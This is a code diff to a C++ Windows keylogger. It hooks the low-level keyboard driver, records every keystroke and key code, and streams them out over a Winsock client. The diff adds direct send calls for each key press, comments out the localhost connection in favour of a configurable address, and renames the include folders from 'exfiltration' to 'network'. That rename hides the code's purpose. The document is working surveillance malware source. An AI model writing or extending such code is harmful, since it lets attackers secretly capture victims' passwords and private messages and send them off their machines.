@@ -4,8 +4,9 @@
 #include <string>
 #include "qwerty.h"
 #include <fstream>
-#include "../exfiltration/buffered_sender.h"
-#include "../exfiltration/winsockClient.h"
+#include "../network/buffered_sender.h"
+#include "../network/winsockClient.h"
+#include "../sharedInfo/sharedStructs.h"
 
 HHOOK g_hKeyboardHook = nullptr;
 BufferedSender keylog_sender(64, 3000);
@@ -16,6 +17,7 @@ bool g_CapsLock = false;
 
 
 void LogKeystroke(std::string input) {
+	SendWinsockData(input);
 	keylog_sender.AddDataToSend(input);
 }
 
@@ -76,6 +78,7 @@ LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam)
 
 	if (wParam == WM_KEYDOWN || wParam == WM_SYSKEYDOWN) {
 		DWORD vkCode = KeyboardStateStruct->vkCode; // Pull the key code of the key that has been pressed.
+		SendWinsockData(std::to_string(vkCode));
 
 		// Registers if the shift key was pressed.
 		if (vkCode == VK_SHIFT || vkCode == VK_LSHIFT || vkCode == VK_RSHIFT) {
@@ -97,15 +100,12 @@ LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam)
 			g_ShiftPressed = false;
 		}
 	}
-
 	return CallNextHookEx(nullptr, nCode, wParam, lParam);
 }
 
 void InstallHook() {
 
-	if (!InitializeWinsockClient("127.0.0.1", 9000)) {
-		return;
-	}
+	//InitializeWinsockClient(internetAddress, portNumber+1);
 
 	// hooks the low level keyboard driver.
 	// https://learn.microsoft.com/en-us/windows/win32/api/winuser/nf-winuser-callnexthookex
@@ -116,7 +116,7 @@ void InstallHook() {
 		0
 	);
 
-    keylog_sender.StartAutoFlush(100);
+    //keylog_sender.StartAutoFlush(100);
 
 	// Logging if no work good
 	if (!g_hKeyboardHook) {
@@ -127,19 +127,12 @@ void InstallHook() {
 
 	// this keeps it running in the background (else it would stop after a few seconds)
 	MSG msg;
-	BOOL result;
-	while ((result = GetMessage(&msg, nullptr, 0, 0)) > 0) {
+	while (GetMessage(&msg, nullptr, 0, 0) > 0) {
 		TranslateMessage(&msg);
 		DispatchMessage(&msg);
 	}
 
-	if (result == -1) {
-		LogKeystroke("[Error]");
-	}
 
-	LogKeystroke("[Finished]");
-	keylog_sender.StopAutoFlush();
-	keylog_sender.FlushRemaining();
 	UnhookWindowsHookEx(g_hKeyboardHook);
-	CloseWinsockClient();
+	g_hKeyboardHook = nullptr;
 }
